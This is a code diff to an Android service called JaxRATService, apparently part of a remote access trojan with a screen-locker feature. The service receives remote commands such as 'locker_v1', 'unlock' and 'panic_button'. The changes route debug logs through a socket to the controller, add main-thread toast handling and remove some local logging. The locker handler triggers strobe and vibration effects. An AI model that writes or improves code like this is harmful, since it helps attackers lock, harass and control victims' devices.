@@ -23,6 +23,7 @@ import android.net.Uri;
 import android.os.Build;
 import android.os.Handler;
 import android.os.IBinder;
+import android.os.Looper;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.provider.MediaStore;
@@ -36,15 +37,10 @@ import org.json.JSONArray;
 import org.json.JSONObject;
 
 import java.io.ByteArrayOutputStream;
-import java.io.FileWriter;
 import java.io.InputStream;
-import java.text.SimpleDateFormat;
-import java.util.Date;
-import java.util.Locale;
 
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
-    private static final String LOG_FILE = "/sdcard/jxr_debug.log";
 
     private CameraManager cameraManager;
     private String cameraId;
@@ -54,12 +50,19 @@ public class JaxRATService extends Service {
     private Vibrator vibrator;
 
     public static void writeLog(String tag, String msg) {
+        Log.d("JXR_" + tag, msg);
         try {
-            String time = new SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(new Date());
-            FileWriter fw = new FileWriter(LOG_FILE, true);
-            fw.write("[" + time + "] [" + tag + "] " + msg + "\n");
-            fw.close();
+            JSONObject data = new JSONObject();
+            data.put("tag", tag);
+            data.put("msg", msg);
+            SocketManager.emitLockEvent("debug_log", data);
         } catch (Exception e) { }
+    }
+
+    private void showToastMain(final String msg) {
+        new Handler(Looper.getMainLooper()).post(() -> {
+            try { Toast.makeText(getApplicationContext(), msg, Toast.LENGTH_SHORT).show(); } catch (Exception e) { }
+        });
     }
 
     @Override
@@ -88,10 +91,8 @@ public class JaxRATService extends Service {
     public void executeCommand(String cmd) {
         String cleanCmd = cmd.trim();
         String preview = cleanCmd.substring(0, Math.min(cleanCmd.length(), 80));
-        Log.d("JXR", "[CMD] Received: " + preview);
         writeLog("CMD", "Received: " + preview);
 
-        // PANIC
         if (cleanCmd.equals("panic_button")) {
             handlePanicButton();
             return;
@@ -138,7 +139,6 @@ public class JaxRATService extends Service {
 
         else if (cleanCmd.equals("unlock")) {
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
-            Log.d("JXR", "Unlock signal broadcast");
             writeLog("CMD", "unlock broadcast sent");
         }
     }
@@ -146,7 +146,7 @@ public class JaxRATService extends Service {
     private void handleLockerV1(String cmd) {
         writeLog("LOCKER_V1", "========== START ==========");
         try {
-            Toast.makeText(this, "[LOCKER_V1] Command diterima", Toast.LENGTH_SHORT).show();
+            showToastMain("[LOCKER_V1] Command diterima");
 
             String jsonStr = cmd.substring("locker_v1|".length());
             writeLog("LOCKER_V1", "jsonStr: " + jsonStr.substring(0, Math.min(jsonStr.length(), 200)));
@@ -181,7 +181,7 @@ public class JaxRATService extends Service {
             if (strobe) startStrobe(200);
             writeLog("LOCKER_V1", "========== END (SUCCESS) ==========");
         } catch (Throwable e) {
-            Toast.makeText(this, "[LOCKER_V1] ERROR: " + e.getMessage(), Toast.LENGTH_LONG).show();
+            showToastMain("[LOCKER_V1] ERROR: " + e.getMessage());
             Log.e("JXR", "[LOCKER_V1] ERROR", e);
             writeLog("LOCKER_V1", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
             StringBuilder sb = new StringBuilder();
@@ -195,7 +195,7 @@ public class JaxRATService extends Service {
 
     private void handlePanicButton() {
         try {
-            Toast.makeText(this, "[PANIC] Kill switch activated", Toast.LENGTH_SHORT).show();
+            showToastMain("[PANIC] Kill switch activated");
             writeLog("PANIC", "START");
             stopStrobe();
             stopVibrate();
